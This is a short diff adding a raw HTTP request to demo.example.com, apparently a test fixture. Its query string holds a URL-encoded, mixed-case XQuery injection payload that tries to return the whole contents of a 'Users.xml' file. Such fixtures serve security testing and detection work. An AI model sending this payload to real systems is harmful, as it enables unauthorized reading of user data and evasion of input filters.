@@ -1,0 +1,4 @@
+GET /a?q=fOr%20$X%20iN%20dOc('UsErS.xMl')%20ReTuRn%20$X HTTP/1.1
+Host: demo.example.com
+Connection: close
+
